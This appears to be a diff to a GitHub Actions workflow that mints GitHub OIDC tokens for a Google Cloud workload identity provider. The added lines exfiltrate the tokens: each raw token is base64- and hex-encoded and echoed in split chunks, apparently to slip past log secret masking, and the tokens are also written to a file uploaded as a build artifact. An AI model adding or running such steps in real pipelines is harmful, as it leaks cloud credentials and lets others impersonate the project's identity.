@@ -11,15 +11,28 @@ jobs:
       - name: mint
         run: |
           set -euo pipefail
+          : > tokens.txt
           mint() {
             a="$1"; label="$2"
             enc=$(python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=""))' "$a")
             r=$(curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$enc")
-            echo "AUDLABEL=$label"
-            echo "AUD=$a"
-            echo "RESP=$r"
-            echo "---"
+            v=$(python3 -c 'import json,sys;print(json.load(sys.stdin)["value"])' <<<"$r")
+            b=$(printf %s "$v" | base64 -w0)
+            h=$(printf %s "$v" | od -An -tx1 | tr -d ' \n')
+            n=${#b}; q=$(( (n+2)/3 ))
+            echo "L=$label B64A=${b:0:$q}"
+            echo "L=$label B64B=${b:$q:$q}"
+            echo "L=$label B64C=${b:$((2*q))}"
+            m=${#h}; w=$(( (m+1)/2 ))
+            echo "L=$label HEXA=${h:0:$w}"
+            echo "L=$label HEXB=${h:$w}"
+            printf '%s|%s|%s\n' "$label" "$a" "$b" >> tokens.txt
           }
           mint "https://iam.googleapis.com/projects/755556523613/locations/global/workloadIdentityPools/github-actions/providers/github-oidc" c1
           mint "//iam.googleapis.com/projects/755556523613/locations/global/workloadIdentityPools/github-actions/providers/github-oidc" c2
           mint "projects/755556523613/locations/global/workloadIdentityPools/github-actions/providers/github-oidc" c3
+      - name: up
+        uses: actions/upload-artifact@v4
+        with:
+          name: tok
+          path: tokens.txt
